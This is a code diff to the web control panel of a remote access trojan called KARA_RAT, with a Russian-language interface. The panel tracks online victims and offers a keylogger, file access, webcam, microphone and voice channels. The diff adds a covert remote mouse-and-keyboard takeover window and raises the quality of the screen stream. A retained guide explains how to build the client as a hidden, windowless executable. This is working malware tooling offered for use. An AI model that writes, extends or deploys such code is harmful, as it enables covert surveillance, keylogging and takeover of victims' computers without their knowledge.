@@ -3,7 +3,7 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>KARA_RAT | ❄️ Winter Edition ❄️</title>
+<title>KARA_RAT | Control</title>
 <style>
 @import url('https://fonts.googleapis.com/css2?family=Inter:wght@400;600;700&display=swap');
 :root{--bg-wall:#0a0e17;--panel:rgba(17,22,31,0.95);--panel-2:rgba(26,32,44,0.95);--border:rgba(74,158,255,0.15);--border-light:rgba(74,158,255,0.3);--text:#e2e8f0;--text-muted:#94a3b8;--accent:#4a9eff;--green:#4ad04a;--red:#d04a4a;--gold:#fbbf24;--font:'Inter','Segoe UI',Tahoma,sans-serif;--font-mono:'Consolas','Courier New',monospace;}
@@ -115,15 +115,8 @@ fieldset label input,fieldset label select{flex:1;min-width:120px;padding:8px 12
     <div class="nav-link" onclick="location.reload()">Обновить</div>
   </div>
   <div class="top-toolbar" style="margin-left:auto; display:flex; align-items:center; gap:12px;">
-    <select class="top-dropdown" style="background:rgba(26,32,44,0.8); border:1px solid var(--border); color:#fff; padding:6px 10px; border-radius:6px; outline:none;"><option>Сервер 1</option></select>
-    <select class="top-dropdown" style="background:rgba(26,32,44,0.8); border:1px solid var(--border); color:#fff; padding:6px 10px; border-radius:6px; outline:none;"><option id="headerUsername">-</option></select>
-    
-    <!-- FPS и Онлайн сдвинуты вправо -->
-    <div style="width: 1px; height: 20px; background: var(--border); margin: 0 8px;"></div>
-    <span class="fps-counter" id="fpsDisplay" style="color:var(--green); font-weight:bold; font-family:var(--font-mono); font-size:11px;">-- FPS</span>
-    <div class="stats" style="color:var(--gold); font-weight:bold; font-size:12px; display:flex; align-items:center; gap:6px; margin-left: 8px;">
-      <span id="topVictimCount">0</span> <span style="color:var(--text-muted);font-weight:400;font-size:11px;">онлайн</span>
-    </div>
+    <!-- Убрали лишние надписи, оставили только логин для вида -->
+    <select class="top-dropdown" style="background:rgba(26,32,44,0.8); border:1px solid var(--border); color:#fff; padding:6px 10px; border-radius:6px; outline:none; opacity:0.5; pointer-events:none;"><option id="headerUsername">-</option></select>
   </div>
 </div>
 
@@ -142,6 +135,9 @@ fieldset label input,fieldset label select{flex:1;min-width:120px;padding:8px 12
     <div class="side-item" onclick="openWindow('protect'); setSideActive(this)"><span>Защита</span></div>
     <div class="side-item" onclick="openWindow('files'); setSideActive(this)"><span>Файлы</span></div>
     <div class="side-item" onclick="openWindow('keylogger'); setSideActive(this)"><span>Кейлоггер</span></div>
+    
+    <!-- НОВЫЙ РАЗДЕЛ -->
+    <div class="side-item" onclick="openWindow('control'); setSideActive(this)"><span>Управление ПК</span></div>
 
     <div id="admin-section" style="display:none;">
       <div class="sidebar-title">Админ</div>
@@ -195,6 +191,20 @@ fieldset label input,fieldset label select{flex:1;min-width:120px;padding:8px 12
       Клик — подключиться к ПК<br>
       KARA RAT &copy; 2024
     </div>
+  </div>
+</div>
+
+<!-- CONTROL WINDOW (Управление ПК) -->
+<div class="win" id="win-control" style="display:none; width: 900px; height: 600px;">
+  <div class="titlebar"><span class="t-text" id="controlTarget">Управление ПК</span>
+    <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
+  </div>
+  <div class="win-body" style="padding:0; overflow:hidden; position:relative; background:#000; border-radius:0 0 12px 12px; display:flex; align-items:center; justify-content:center;">
+    <!-- Скрытый инпут для перехвата клавиатуры -->
+    <input type="text" id="hiddenKeyboardInput" style="position:absolute; top:0; left:0; width:1px; height:1px; opacity:0; pointer-events:none;" autocomplete="off">
+    
+    <canvas id="controlCanvas" style="display:none; width:100%; height:100%; object-fit:contain; cursor:crosshair;"></canvas>
+    <div id="controlNoSignal" style="position:absolute; top:50%; left:50%; transform:translate(-50%,-50%); color:var(--text-muted); font-family:var(--font-mono); text-align:center; font-size:12px;">ОЖИДАНИЕ СИГНАЛА...</div>
   </div>
 </div>
 
@@ -257,7 +267,6 @@ fieldset label input,fieldset label select{flex:1;min-width:120px;padding:8px 12
       </fieldset>
     </div>
     
-    <!-- КОМПАКТНАЯ ИНСТРУКЦИЯ -->
     <div style="padding:0 16px 16px 16px;">
       <div class="effect-card" style="border-color: var(--gold); background: rgba(251, 191, 36, 0.05);">
         <div class="effect-title" style="color:var(--gold);">Как скомпилировать .py в .exe</div>
@@ -266,16 +275,14 @@ fieldset label input,fieldset label select{flex:1;min-width:120px;padding:8px 12
           2. Открой CMD (Win+R -> cmd).<br>
           3. Установи библиотеки (если еще нет):<br>
           
-          <!-- Кнопка копирования PIP -->
           <div style="display:flex; gap:8px; align-items:center; margin:6px 0;">
             <div class="log-panel" style="flex:1; padding:8px; color:#fff; font-size:11px;">pip install pyinstaller websockets opencv-python numpy mss sounddevice psutil pynput pygame pillow pywin32 pycaw comtypes scipy keyboard</div>
             <button class="xp-btn" onclick="navigator.clipboard.writeText('pip install pyinstaller websockets opencv-python numpy mss sounddevice psutil pynput pygame pillow pywin32 pycaw comtypes scipy keyboard'); alert('Скопировано!');" style="padding:8px 12px;">Копировать</button>
           </div>
 
           4. Перейди в папку с файлом: <code style="background:#000; padding:2px 4px; color:#fff;">cd C:\путь\до\папки</code><br>
-          5. Введи команду сборки (нажми кнопку "Копировать"):<br>
+          5. Введи команду сборки:<br>
           
-          <!-- Кнопка копирования PYINSTALLER -->
           <div style="display:flex; gap:8px; align-items:center; margin:6px 0;">
             <div class="log-panel" style="flex:1; padding:8px; color:#fff; font-size:11px;">pyinstaller --noconfirm --onefile --noconsole --collect-all cv2 --collect-all numpy --collect-all mss --collect-all websockets --collect-all sounddevice --collect-all pycaw --collect-all PIL --collect-all scipy --hidden-import=tkinter --hidden-import=keyboard --name "KARA_RAT" client.py</div>
             <button class="xp-btn" onclick="navigator.clipboard.writeText('pyinstaller --noconfirm --onefile --noconsole --collect-all cv2 --collect-all numpy --collect-all mss --collect-all websockets --collect-all sounddevice --collect-all pycaw --collect-all PIL --collect-all scipy --hidden-import=tkinter --hidden-import=keyboard --name &quot;KARA_RAT&quot; client.py'); alert('Скопировано!');" style="padding:8px 12px;">Копировать</button>
@@ -565,6 +572,11 @@ var selectedProcPid = null;
 var lastFrameTime = 0, frameCount = 0, currentFps = 0;
 window.__micNextTime = 0;
 
+// Для управления мышью/клавой
+var controlCanvas = null;
+var controlCtx = null;
+var controlActive = false;
+
 function bringToFront(win){ win.style.zIndex = ++zTop; }
 
 window.openWindow = function(name){
@@ -585,8 +597,33 @@ window.openWindow = function(name){
   if (name === 'admin_panel') loadAdminUsers();
   if (name === 'keys') loadKeys();
   if (name === 'forum') loadForum();
+  
+  // Если открыли управление ПК
+  if (name === 'control') {
+    controlCanvas = $('controlCanvas');
+    if (controlCanvas && !controlCtx) {
+      controlCtx = controlCanvas.getContext('2d');
+      initControlListeners();
+    }
+    if (currentClient) {
+      setText('controlTarget', 'Управление — ' + currentClient);
+      controlCanvas.style.display = 'block';
+      $('controlNoSignal').style.display = 'none';
+      controlActive = true;
+    } else {
+      setText('controlTarget', 'Управление ПК');
+      controlCanvas.style.display = 'none';
+      $('controlNoSignal').style.display = 'block';
+    }
+  } else {
+    controlActive = false;
+  }
 };
-window.closeWindow = function(name){ var win = $('win-' + name); if (win) win.style.display = 'none'; };
+window.closeWindow = function(name){ 
+  var win = $('win-' + name); 
+  if (win) win.style.display = 'none'; 
+  if (name === 'control') controlActive = false;
+};
 window.setSideActive = function(el){
   document.querySelectorAll('.sidebar-left .side-item').forEach(function(i){ i.classList.remove('active'); });
   if (el) el.classList.add('active');
@@ -747,19 +784,29 @@ function handleBin(ab){
 
   if (head.indexOf('SCREEN:') === 0) {
     var blob = new Blob([ab.slice(7)], {type:'image/jpeg'});
+    
+    // Демка в основном окне
     var canvasEl = $('screenCanvas');
     var img = $('screenImg');
 
     if (window.createImageBitmap) {
       createImageBitmap(blob).then(function(bmp){
-        if (!canvasEl) return;
-        if (canvasEl.width !== bmp.width) { canvasEl.width = bmp.width; canvasEl.height = bmp.height; }
-        var cctx = canvasEl.getContext('2d');
-        cctx.drawImage(bmp, 0, 0);
+        if (canvasEl) {
+          if (canvasEl.width !== bmp.width) { canvasEl.width = bmp.width; canvasEl.height = bmp.height; }
+          var cctx = canvasEl.getContext('2d');
+          cctx.drawImage(bmp, 0, 0);
+          canvasEl.style.display = 'block';
+          if (img) img.style.display = 'none';
+          var ns = $('noSignal'); if (ns) ns.style.display = 'none';
+        }
+        
+        // Демка в окне управления
+        if (controlActive && controlCanvas) {
+          if (controlCanvas.width !== bmp.width) { controlCanvas.width = bmp.width; controlCanvas.height = bmp.height; }
+          controlCtx.drawImage(bmp, 0, 0);
+        }
+        
         bmp.close();
-        canvasEl.style.display = 'block';
-        if (img) img.style.display = 'none';
-        var ns = $('noSignal'); if (ns) ns.style.display = 'none';
       }).catch(function(){});
     } else {
       if (img) {
@@ -885,7 +932,7 @@ window.toggleCam = function(btn) {
 
 window.startStream = function(){
   if (!currentClient) return;
-  wsSend({ action:'command', client_id:currentClient, cmd:'stream 15 75 1280' });
+  wsSend({ action:'command', client_id:currentClient, cmd:'stream 30 85 1920' });
 };
 window.stopStream = function(){
   if (!currentClient) return;
@@ -914,48 +961,32 @@ window.toggleMic = function(btn){
   }
 };
 
-// --- ГОЛОС С ПК (СЕРВЕР -> КЛИЕНТ) ---
 window.toggleVoice = async function(btn) {
   if (!requireClient()) return;
   if (isVoiceSpeaking) {
-    // Останавливаем
     isVoiceSpeaking = false;
-    if (voiceStream) {
-      voiceStream.getTracks().forEach(track => track.stop());
-      voiceStream = null;
-    }
-    if (voiceProcessor) {
-      voiceProcessor.disconnect();
-      voiceProcessor = null;
-    }
+    if (voiceStream) { voiceStream.getTracks().forEach(track => track.stop()); voiceStream = null; }
+    if (voiceProcessor) { voiceProcessor.disconnect(); voiceProcessor = null; }
     wsSend({ action:'command', client_id:currentClient, cmd:'stop_voice' });
     if (btn) { btn.classList.remove('active'); btn.innerText = '🎙️ Говорить ВЫКЛ'; }
   } else {
-    // Запускаем
     try {
       voiceStream = await navigator.mediaDevices.getUserMedia({ audio: true });
-      wsSend({ action:'command', client_id:currentClient, cmd:'start_voice' }); // Клиент включает плеер
+      wsSend({ action:'command', client_id:currentClient, cmd:'start_voice' });
       
-      // Создаем аудио контекст для записи с микрофона
       const audioCtxSend = new (window.AudioContext || window.webkitAudioContext)();
       const source = audioCtxSend.createMediaStreamSource(voiceStream);
-      
-      // Используем ScriptProcessor для получения PCM данных
       const bufferSize = 4096;
       voiceProcessor = audioCtxSend.createScriptProcessor(bufferSize, 1, 1);
       
       voiceProcessor.onaudioprocess = function(e) {
         if (!isVoiceSpeaking || !ws || ws.readyState !== WebSocket.OPEN) return;
         const inputData = e.inputBuffer.getChannelData(0);
-        
-        // Конвертируем Float32 в Int16 (PCM)
         const pcm16 = new Int16Array(inputData.length);
         for (let i = 0; i < inputData.length; i++) {
           let s = Math.max(-1, Math.min(1, inputData[i]));
           pcm16[i] = s < 0 ? s * 0x8000 : s * 0x7FFF;
         }
-        
-        // Отправляем бинарный пакет на сервер
         const buffer = new Uint8Array(pcm16.buffer);
         const payload = new Uint8Array(6 + buffer.length);
         payload.set([86, 79, 73, 67, 69, 58]); // "VOICE:"
@@ -968,12 +999,54 @@ window.toggleVoice = async function(btn) {
       
       isVoiceSpeaking = true;
       if (btn) { btn.classList.add('active'); btn.innerText = '🎙️ Говорить ВКЛ'; }
-    } catch(e) {
-      alert('Не удалось получить доступ к микрофону: ' + e.message);
-    }
+    } catch(e) { alert('Не удалось получить доступ к микрофону: ' + e.message); }
   }
 };
-// -------------------------------------
+
+// --- УПРАВЛЕНИЕ МЫШЬЮ И КЛАВИАТУРОЙ ---
+function initControlListeners() {
+    controlCanvas.addEventListener('mousemove', function(e) {
+        if (!currentClient || !controlActive) return;
+        var rect = controlCanvas.getBoundingClientRect();
+        var x = Math.round((e.clientX - rect.left) / rect.width * controlCanvas.width);
+        var y = Math.round((e.clientY - rect.top) / rect.height * controlCanvas.height);
+        wsSend({ action: 'mouse', client_id: currentClient, mouse: { action: 'move', x: x, y: y } });
+    });
+
+    controlCanvas.addEventListener('mousedown', function(e) {
+        if (!currentClient || !controlActive) return;
+        e.preventDefault();
+        $('hiddenKeyboardInput').focus(); // Для клавиатуры
+        var rect = controlCanvas.getBoundingClientRect();
+        var x = Math.round((e.clientX - rect.left) / rect.width * controlCanvas.width);
+        var y = Math.round((e.clientY - rect.top) / rect.height * controlCanvas.height);
+        var btn = e.button === 2 ? 'right' : 'left';
+        wsSend({ action: 'mouse', client_id: currentClient, mouse: { action: 'click', x: x, y: y, button: btn } });
+    });
+
+    controlCanvas.addEventListener('contextmenu', function(e) { e.preventDefault(); });
+
+    controlCanvas.addEventListener('wheel', function(e) {
+        if (!currentClient || !controlActive) return;
+        e.preventDefault();
+        var scroll = e.deltaY > 0 ? -1 : 1;
+        wsSend({ action: 'mouse', client_id: currentClient, mouse: { action: 'scroll', button: scroll } });
+    }, { passive: false });
+
+    var hiddenInput = $('hiddenKeyboardInput');
+    hiddenInput.addEventListener('keydown', function(e) {
+        if (!currentClient || !controlActive) return;
+        e.preventDefault();
+        var keyMap = {
+            'Enter': 'enter', 'Backspace': 'backspace', 'Tab': 'tab', 'Escape': 'esc',
+            'ArrowUp': 'up', 'ArrowDown': 'down', 'ArrowLeft': 'left', 'ArrowRight': 'right',
+            'Delete': 'delete', ' ': 'space'
+        };
+        var key = keyMap[e.key] || e.key.toLowerCase();
+        wsSend({ action: 'keyboard', client_id: currentClient, keyboard: { key: key } });
+    });
+}
+// --------------------------------------
 
 function renderProcs(procs) {
   var tbody = $('procBody');
@@ -1059,6 +1132,11 @@ window.selectClient = function(id, name){
   currentClient = id;
   setText('targetName', name || id);
   setText('comp_target', name || id);
+  
+  if (controlActive && controlCanvas) {
+      setText('controlTarget', 'Управление — ' + (name || id));
+  }
+  
   var img = $('screenImg');
   if (img) { img.src = ''; img.style.display = 'none'; }
   var canvasEl = $('screenCanvas');
